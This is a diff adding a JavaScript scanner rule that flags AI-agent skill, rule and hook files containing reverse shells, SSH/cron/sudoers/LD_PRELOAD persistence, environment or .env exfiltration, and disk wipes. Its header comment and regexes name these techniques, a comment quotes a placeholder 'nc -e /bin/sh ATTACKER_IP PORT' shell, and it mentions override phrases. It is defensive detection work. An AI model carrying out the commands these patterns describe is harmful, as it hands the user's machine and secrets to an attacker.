@@ -1,0 +1,112 @@
+// A command in an agent's skill, rule file, slash command or hook that hands the machine to someone else: a reverse
+// shell, a way back in that survives a reboot, the environment piped to a server, or a wipe of the whole disk.
+// agent-remote-exec covers code fetched and run; this covers what that code, or the file itself, then does.
+//   reverse shell: nc or ncat with -e or --exec, a netcat socket piped into a shell, a named-pipe ("backpipe")
+//     shell, output redirected to /dev/tcp, socat with EXEC: or SYSTEM:, and python, perl, ruby, php or node
+//     one-liners that open a socket and start a shell on it
+//   persistence: a write to ~/.ssh/authorized_keys (not your own id_*.pub), to sudoers, PAM, /etc/ld.so.preload,
+//     /etc/rc.local, /etc/profile.d, the system cron folders or cron spool; a crontab installed from a temp folder;
+//     a cron line, shell rc line or systemd ExecStart that runs something from /tmp, /var/tmp or /dev/shm or
+//     fetches code; LD_PRELOAD pointing into a temp or hidden folder
+//   exfiltration: the whole environment (printenv, env, export, /proc/self/environ) piped to curl, wget or nc, and a
+//     .env file uploaded with curl
+//   destruction: rm -rf of /, /*, a top-level system folder, ~ or $HOME
+// Adapted from the HIGH rules of scripts/skill-scan.sh in aeon (aeonfun/aeon, commit d8270ba, MIT; see LICENSES/),
+// whose labelled fixtures are the test cases: the write has to be a real redirect, tee, cp, mv or install into the
+// target, so prose ("authorized_keys must be mode 600"), a markdown quote and reading a file (crontab -l, cat
+// /etc/sudoers) pass. A line that tells the agent not to do it ("never run rm -rf /") or lists it in a permission
+// deny rule (Bash(rm -rf /*)) passes too.
+// Left out on purpose: `curl https://<host>/x | sh` from a named host, process substitution and eval of a download
+// (an installer's choice, see agent-remote-exec), a token sent as a query or form value (weather and maps APIs take
+// keys that way), `rm -rf *` (a build step after cd), and "ignore previous instructions" phrases, which security
+// skills quote as examples.
+import { INSTRUCTIONS, HOOKS, PLUGIN_PARTS, isPluginPart } from './hidden-instruction-char.mjs';
+import { SKILLS, decode } from './agent-remote-exec.mjs';
+
+const SH = String.raw`(?:sudo\s+(?:-\S+\s+)*)?(?:\/(?:usr\/)?bin\/)?(?:ba|z|da|k)?sh\b`;
+const NC = String.raw`(?:^|[\s;&|(\x60'"/])(?:nc|ncat|netcat)(?:\.\w+)?\b`;
+const TEMP = String.raw`(?:\/tmp|\/var\/tmp|\/dev\/shm)\/`;
+// a fetch, a raw socket or a decoded payload: what turns a cron line or an rc line into a way in
+const PAYLOAD = new RegExp(String.raw`\b(?:curl|wget)\b|${NC}\s|\/dev\/(?:tcp|udp)\/|base64\s+(?:-d|--decode|-D)\b|\bsocat\b`, 'i');
+// a write into a target: a redirect that follows a command (not a markdown quote at the start of a line, not => or
+// -> or an HTML tag), tee, or a cp, mv, install or ln whose last argument is the target
+const into = (target) => new RegExp(String.raw`(?:(?<=[\w'")\]}]\s*|\s)>>?|\btee\s+(?:-a\s+|--append\s+)?|\b(?:cp|mv|install|ln)\s+[^|;&\n]*\s)\s*["']?${target}`);
+const HOME = String.raw`(?:~|\$HOME|\$\{HOME\}|\/root|\/home\/[\w.-]+|\/Users\/[\w.-]+)`;
+
+const AUTH_KEYS = into(String.raw`${HOME}?\/?\.ssh\/authorized_keys2?\b`);
+// your own public key (ssh-copy-id by hand), or a key passed in as a variable by a setup script: the key's owner is
+// whoever runs it
+const OWN_KEY = new RegExp(String.raw`${HOME}\/\.ssh\/id_\w+\.pub\b|^[^>|]*["'\s]\$\{?[A-Z_]*(?:KEY|PUB)[A-Z_]*\}?["'\s][^|]*>>?`);
+const SYSTEM_SPOTS = into(String.raw`(?:\/etc\/(?:sudoers(?:\.d\/\S*)?|pam\.d\/\S+|ld\.so\.preload|rc\.local|profile\.d\/\S+|cron\.(?:d|hourly|daily|weekly|monthly)\/\S*|crontab)|\/var\/spool\/cron\/\S*)(?=["'\s;&|)]|$)`);
+const SHELL_RC = into(String.raw`${HOME}\/\.(?:bashrc|zshrc|profile|bash_profile|bash_login|zprofile|zshenv|zlogin)\b`);
+// five schedule fields, one of them with a *: a list of port numbers isn't a schedule
+const CRON_LINE = /(?:^|['"\s])((?:[\d*/,-]+\s+){4}[\d*/,-]+)\s+(?:root\s+)?(\S+)/;
+const CRONTAB_PIPE = /\|\s*crontab\s+(?:-u\s+\S+\s+)?-(?=\s|$)/;
+const CRONTAB_TEMP = new RegExp(String.raw`\bcrontab\s+(?:-u\s+\S+\s+)?["']?${TEMP}`);
+const EXEC_START = new RegExp(String.raw`^\s*ExecStart(?:Pre|Post)?\s*=\s*[-@:+!]*(?:${TEMP}|\S*\/\.[^/\s]+$)`);
+const PRELOAD = new RegExp(String.raw`\bLD_PRELOAD=["']?(?:${TEMP}|${HOME}\/\.|\S*\/\.[\w-]+\/)\S*\.so\b`);
+
+const REVERSE = [
+  new RegExp(String.raw`${NC}[^\n|;&]*\s(?:-e|-c|--exec|--sh-exec|--lua-exec)\s+\S`),
+  new RegExp(String.raw`${NC}\s[^\n|;&]*\|\s*${SH}`),
+  new RegExp(String.raw`\bmkfifo\b.*${NC}\s`),
+  /(?:>&?|&>)\s*\/dev\/(?:tcp|udp)\/(?!(?:localhost|127\.|0\.0\.0\.0)\b)[^/\s]+\/\S+/,
+  /\b(?:ba)?sh\s+-i\b.*\/dev\/(?:tcp|udp)\//,
+  /\bsocat\b.*\b(?:EXEC|SYSTEM):/i,
+];
+// an interpreter one-liner that opens a socket and hands it a shell
+const ONE_LINER = /\b(?:python[23]?|perl|ruby|php|node)\b\s.*-(?:c|e|r)\w*\s/;
+const SOCKET = /socket\.socket|\bsocket\.create_connection|IO::Socket|\bTCPSocket\b|\bfsockopen\b|net\.(?:Socket|connect)|require\(['"]net['"]\)/;
+const SHELL_ON_IT = /\bdup2\b|pty\.spawn|\/bin\/(?:ba)?sh\b|child_process|\bexec\s*\(|\bexec\s+sprintf|\bspawn\(/;
+
+const ENV_DUMP = /(?:^|[\s;&(\x60"'])(?:printenv|env|export|set|cat\s+\/proc\/(?:self|\d+)\/environ)\s*\|\s*(?:curl|wget|nc|ncat)\b/;
+const ENV_UPLOAD = /\b(?:curl|wget)\b[^\n]*(?:\s-d\s*|--data(?:-binary|-raw)?[\s=]|\s-F\s*["']?[\w-]+=|\s-T\s*|--upload-file[\s=]|--post-file[\s=])["']?@?\S*(?:^|\/)?\.env(?:\.(?!example\b|sample\b|template\b|dist\b)[\w-]+)?(?=["'\s;&|)]|$)/;
+const ENV_TO_SOCKET = /\.env(?:\.[\w-]+)?\s*>\s*\/dev\/(?:tcp|udp)\/(?!(?:localhost|127\.|0\.0\.0\.0)\b)/;
+
+const WIPE = /\brm\s+(?:-[a-zA-Z]*(?:r[a-zA-Z]*f|f[a-zA-Z]*r)[a-zA-Z]*|-[rR]\s+-f|-f\s+-[rR]|--recursive\s+--force|--force\s+--recursive)\s+(?:--no-preserve-root\s+)?["']?(?:\/\*?|\/(?:etc|usr|bin|sbin|boot|lib|lib64|var|home|opt|root|srv)\/?\*?|~\/?\*?|\$HOME\/?\*?|\$\{HOME\}\/?\*?)["']?(?=\s|$|[;&|)])/;
+// a line that tells the agent not to do it, or a permission rule that blocks it
+// a line that tells the agent not to do it, a permission rule that blocks it, a line that names it as an attack (a
+// detection rule, an IOC list, a command-injection example), a markdown table row, and a placeholder host
+// (nc -e /bin/sh ATTACKER_IP PORT) are documentation, not orders
+const NOT_AN_ORDER = /\b(?:never|don'?t|do not|must not|mustn'?t|avoid|forbid(?:den)?|prohibit(?:ed)?|block(?:ed|s)?|deny|denied|refuse|dangerous|destructive|disallow(?:ed)?|such as|e\.g\.|for example|for instance|malicious|attacker(?=:)|injection|ioc|indicators?|detect(?:s|ed|ion)?|flag if)\b|\bBash\(|"deny"|^\s*\||\b[A-Z][A-Z_]*_(?:IP|HOST)\b|\bIP\s+PORT\b|\/IP\/PORT\b|['"][^'"\n]*;\s*rm\s/i;
+
+function why(line) {
+  const order = !NOT_AN_ORDER.test(line);
+  if (order && REVERSE.some((r) => r.test(line))) return 'opens a reverse shell';
+  if (order && ONE_LINER.test(line) && SOCKET.test(line) && SHELL_ON_IT.test(line)) return 'opens a reverse shell';
+  if (AUTH_KEYS.test(line) && !OWN_KEY.test(line)) return 'adds a key to authorized_keys (a way back in over SSH)';
+  if (SYSTEM_SPOTS.test(line)) return 'writes to a system file that runs or grants things (sudoers, PAM, preload, cron, rc.local, profile.d)';
+  if (CRONTAB_TEMP.test(line)) return 'installs a crontab from a temp folder';
+  const cron = CRON_LINE.exec(line);
+  if (cron && cron[1].includes('*') && (new RegExp(`^["']?${TEMP}`).test(cron[2]) || PAYLOAD.test(line.slice(cron.index))) && (CRONTAB_PIPE.test(line) || /\becho\b|\bprintf\b|>/.test(line))) return 'schedules a cron job that runs a download or a file in a temp folder';
+  if (SHELL_RC.test(line) && PAYLOAD.test(line)) return 'adds a download or a socket to a shell startup file';
+  if (EXEC_START.test(line)) return 'makes a service that runs a file from a temp or hidden folder';
+  if (PRELOAD.test(line) || into(String.raw`\/etc\/ld\.so\.preload`).test(line)) return 'preloads a library from a temp or hidden folder into other programs';
+  if (order && (ENV_DUMP.test(line) || ENV_TO_SOCKET.test(line))) return 'sends the whole environment (every key in it) over the network';
+  if (order && ENV_UPLOAD.test(line)) return 'uploads a .env file';
+  if (order && WIPE.test(line)) return 'deletes the whole disk, a system folder or the home folder';
+  return null;
+}
+
+export default {
+  id: 'agent-backdoor',
+  severity: 'P1',
+  category: 'agent',
+  since: '0.29.0',
+  what: 'A skill, agent rule file, slash command or agent hook with a command that opens a reverse shell, leaves a way back in (an SSH key, sudoers, PAM, a cron job, a service or a shell startup line that runs a download or a temp file, LD_PRELOAD), sends the whole environment or a .env file away, or wipes the disk or the home folder.',
+  fix: 'Don\'t run it. Remove the skill or file, find out who added it, and if it may have run: check ~/.ssh/authorized_keys, crontab -l, /etc/cron.*, systemd units, shell startup files and /etc/ld.so.preload, and rotate every key in the environment.',
+  files: new RegExp(`${INSTRUCTIONS.source}|${SKILLS.source}|${HOOKS.source}|${PLUGIN_PARTS.source}`, 'i'),
+  dotfiles: true,
+  check(file) {
+    if (PLUGIN_PARTS.test(file.path) && !INSTRUCTIONS.test(file.path) && !SKILLS.test(file.path) && !isPluginPart(file)) return [];
+    const escapes = /\.(?:json|toml)$/i.test(file.path);
+    const out = [];
+    let at = 0;
+    for (const line of file.text.split('\n')) {
+      const reason = why(escapes ? decode(line) : line);
+      if (reason) out.push({ at, snippet: `${reason}: ${line.trim().slice(0, 100)}` });
+      at += line.length + 1;
+    }
+    return out;
+  },
+};
